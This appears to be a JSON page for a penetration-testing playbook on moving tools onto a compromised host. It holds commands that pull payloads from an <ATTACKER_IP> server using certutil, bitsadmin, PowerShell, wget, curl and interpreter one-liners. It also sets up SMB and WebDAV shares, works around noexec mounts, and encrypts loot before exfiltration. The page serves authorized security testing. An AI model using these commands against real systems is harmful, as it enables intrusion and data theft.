@@ -1,0 +1,420 @@
+{
+ "slug": "file-transfer",
+ "title": "File Transfer — Serve, Pull & Verify",
+ "navTitle": "",
+ "icon": "📦",
+ "sector": "exploitation",
+ "group": "exploitation",
+ "groupLabel": "Exploitation & Payloads",
+ "kind": "workflow",
+ "order": 40,
+ "reviewed": "2026-12-06",
+ "tags": [
+  "transfer"
+ ],
+ "description": "getting a tool onto the target is a channel problem before it is a download problem. Find what the target can reach, serve over the protocol that survives the egress rule, and use a binary the host already trusts. Then verify the bytes arrived intact, because a truncated enumeration script looks exactly like a host with nothing to find.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "file-transfer-choose-the-channel",
+   "title": "Choose the channel",
+   "rawTitle": "Choose the channel",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-transfer-01",
+     "n": "01",
+     "title": "Test what the target can reach",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# from Kali: host the payload and watch for the callback\npython3 -m http.server <LOCAL_PORT>\n# on the target (or through the shell): test egress ports\nnc -zv <ATTACKER_IP> 21 22 80 443 445 5985 8000\ncurl -sS -o /dev/null -w \"%{http_code}\\n\" \"http://<ATTACKER_IP>:<LOCAL_PORT>/\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "at least one outbound port that connects. HTTP/HTTPS usually survive; 445 and 5985 depend on the network's egress policy.",
+      "decision": "80/443 reachable → Step 02. Only 445 → Step 05. Nothing outbound → use a target-side interpreter to reach an allowed host, or fall back to a bind channel.",
+      "next": "Step 02.",
+      "mistake": "starting a server on a port the target cannot reach, then blaming the payload. Test the channel first.",
+      "evidence": "the reachable port, the server log line, and the target's response."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-transfer-02",
+     "n": "02",
+     "title": "Serve over HTTP and HTTPS",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cd <PATH>\npython3 -m http.server <LOCAL_PORT> --bind 0.0.0.0\n# TLS when plaintext HTTP is inspected or blocked\nopenssl req -x509 -newkey rsa:2048 -nodes -keyout key.pem -out cert.pem -days 1 -subj \"/CN=<ATTACKER_IP>\"\npython3 -m uploadserver <LOCAL_PORT> --server-certificate cert.pem"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `GET /<BINARY>` line on the server, and the file appearing on the target. The upload server reverses the direction when you need to pull loot back.",
+      "decision": "download works → Step 03 (Windows) or Step 04 (Linux). TLS errors → use `-k` on the client or import the certificate; do not disable verification on a real engagement without recording it.",
+      "next": "Step 03 or 04.",
+      "mistake": "serving from the wrong directory. `http.server` uses the current working directory; `cd` first or the 404 is genuine.",
+      "evidence": "the server's request log, the client command, and the saved file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-pull-from-the-target",
+   "title": "Pull from the target",
+   "rawTitle": "Pull from the target",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-transfer-03",
+     "n": "03",
+     "title": "Use native Windows binaries",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bat",
+       "code": "certutil.exe -urlcache -split -f \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" \"C:\\Windows\\Temp\\<BINARY>\"\ncertutil.exe -verifyctl -split -f \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\"\nbitsadmin /transfer job /priority foreground \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" \"C:\\Windows\\Temp\\<BINARY>\"\npowershell -NoP -Command \"Invoke-WebRequest 'http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>' -OutFile 'C:\\Windows\\Temp\\<BINARY>'\"\npowershell -NoP -Command \"Import-Module BitsTransfer; Start-BitsTransfer -Source 'http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>' -Destination 'C:\\Windows\\Temp\\<BINARY>'\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a reachable HTTP server serving `<BINARY>`. These are LOLBAS techniques; some are monitored by EDR.",
+      "lookFor": "`CertUtil: -urlcache command completed successfully`, a completed BITS job, or a file size that matches the source.",
+      "decision": "the binary lands → verify it (Step 06) and execute. Every method is blocked → try SMB or WebDAV (Step 05).",
+      "next": "Step 06.",
+      "mistake": "downloading to a directory the current user cannot execute from. Use `C:\\Windows\\Temp` or `C:\\Users\\Public`, then check the execution policy for scripts.",
+      "evidence": "the command, the transfer output, the destination path, and the hash."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-transfer-04",
+     "n": "04",
+     "title": "Pull from Linux, or from any host with an interpreter",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "wget -q \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" -O <BINARY>\ncurl -sS \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" -o <BINARY>\npython3 -c 'import urllib.request; urllib.request.urlretrieve(\"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\", \"<BINARY>\")'\nphp -r '$f=file_get_contents(\"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\"); file_put_contents(\"<BINARY>\",$f);'\nperl -e 'use LWP::Simple; getstore(\"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\", \"<BINARY>\");'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a reachable HTTP server. Prefer the native client; use an interpreter only when `wget`/`curl` are missing.",
+      "lookFor": "a file with the same size as the source, then `chmod +x <BINARY>` and run it.",
+      "decision": "the file runs → Step 06. `Permission denied` → check the mount flags (`noexec`) and move to `/tmp` or `/dev/shm`.",
+      "next": "Step 06.",
+      "mistake": "forgetting that `/tmp` can be `noexec` on a hardened host. Test with a tiny binary before uploading the whole toolkit.",
+      "evidence": "the interpreter used, the file size, the mount options if relevant, and the first run."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-transfer-05",
+     "n": "05",
+     "title": "SMB and WebDAV when egress is filtered",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo impacket-smbserver share <PATH> -smb2support -user <USERNAME> -password <PASSWORD>\n# WebDAV over HTTP when 445 is blocked\nsudo wsgidav --host=0.0.0.0 --port=<LOCAL_PORT> --root=<PATH> --auth=anonymous"
+      },
+      {
+       "lang": "bat",
+       "code": "net use \\\\<ATTACKER_IP>\\share /user:<USERNAME> <PASSWORD>\ncopy \\\\<ATTACKER_IP>\\share\\<BINARY> C:\\Windows\\Temp\\<BINARY>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "SMB egress allowed, or HTTP allowed while SMB is blocked. An authenticated share avoids guest-access restrictions on modern Windows.",
+      "lookFor": "the share mounting and the copy completing, or a WebDAV `PROPFIND`/`GET` in the server log.",
+      "decision": "the share mounts → copy the tools and continue. Mount refused → WebDAV, or fall back to HTTPS (Step 02).",
+      "next": "Step 06.",
+      "mistake": "using an unauthenticated share against a host that blocks guest access. Add `-user`/`-password` on the server and the same on `net use`.",
+      "evidence": "the share path, the mount command, the copied file, and the server log."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-protect-and-finish",
+   "title": "Protect and finish",
+   "rawTitle": "Protect and finish",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-transfer-06",
+     "n": "06",
+     "title": "Protect in transit and verify integrity",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sha256sum <BINARY> > <BINARY>.sha256\n# encrypt before exfil when the data is sensitive\nopenssl enc -aes256 -iter 100000 -pbkdf2 -in <OUTPUT_FILE> -out <OUTPUT_FILE>.enc\nopenssl enc -d -aes256 -iter 100000 -pbkdf2 -in <OUTPUT_FILE>.enc -out <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "matching SHA-256 values on both sides, and a decrypted file that opens. Encryption is for data in transit, not a substitute for TLS.",
+      "decision": "hashes match → use the file. They differ → re-transfer; a truncated binary or script will fail in confusing ways later.",
+      "next": "Step 07.",
+      "mistake": "comparing file sizes instead of hashes. One changed byte is enough to break an executable and still look plausible.",
+      "evidence": "both hashes, the encryption command, and the successful decryption."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-transfer-07",
+     "n": "07",
+     "title": "Clean up and record the channel",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# on the target\nrm -f <BINARY> <BINARY>.sha256 <OUTPUT_FILE>.enc\n# on Kali: stop the servers started for this transfer\njobs -l\nkill %1 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "uploaded tools and staged loot removed, listeners stopped, and a note of which channel worked.",
+      "decision": "the engagement continues → keep only the channel note and re-stage when needed. Finished → remove the share, the WebDAV root and the TLS server.",
+      "next": "reporting.",
+      "mistake": "leaving a world-readable share or an upload server running. It is both a finding and a risk.",
+      "evidence": "the cleanup commands, the channel that worked, and the hash of anything retained."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "transfer",
+     "tags": [
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "80/443 reachable",
+       "HTTP or HTTPS server (Step 02)",
+       "Try SMB first"
+      ],
+      [
+       "Only 445 reachable",
+       "Authenticated SMB share (Step 05)",
+       "Use a guest share"
+      ],
+      [
+       "`certutil` blocked",
+       "BITS, PowerShell or SMB (Steps 03/05)",
+       "Repeat the same command"
+      ],
+      [
+       "No `wget`/`curl`",
+       "Interpreter one-liner (Step 04)",
+       "Assume transfer is impossible"
+      ],
+      [
+       "`/tmp` is `noexec`",
+       "Move to `/dev/shm` or `$HOME`",
+       "chmod harder"
+      ],
+      [
+       "Hash mismatch",
+       "Re-transfer (Step 06)",
+       "Run the file anyway"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`404` on download",
+       "Wrong server directory",
+       "`cd` to the file's directory"
+      ],
+      [
+       "Connection refused",
+       "Server bound to localhost",
+       "`--bind 0.0.0.0`"
+      ],
+      [
+       "TLS error",
+       "Self-signed certificate",
+       "Use `-k`, or trust the cert"
+      ],
+      [
+       "SMB mount fails",
+       "Guest access blocked",
+       "Add credentials to server and client"
+      ],
+      [
+       "Executable will not run",
+       "`noexec` mount",
+       "Use `/dev/shm` or `$HOME`"
+      ],
+      [
+       "File size differs",
+       "Truncated transfer",
+       "Re-download and compare hashes"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The reachable egress port and the server log line.",
+      "The exact download command and the destination path.",
+      "The SHA-256 of the source and the destination.",
+      "The channel used (HTTP, HTTPS, SMB, WebDAV, interpreter).",
+      "The cleanup commands and confirmation the server stopped."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`python3 -m http.server --help`, `certutil /?`, `bitsadmin /?`.",
+      "LOLBAS:",
+      "GTFOBins:",
+      "Impacket:",
+      "WsgiDAV:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-transfer-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `python3`, `openssl`, `curl`, `wget`, `base64`, `smbclient` and `impacket` tooling. Windows binaries (`certutil`, `bitsadmin`) are named from the target side and were not executed here. No target was contacted, so every step is **Documented**. Egress rules, mount flags and EDR behaviour are environment dependent; Steps 03–05 are **Advanced** and move files onto the target."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 8
+}
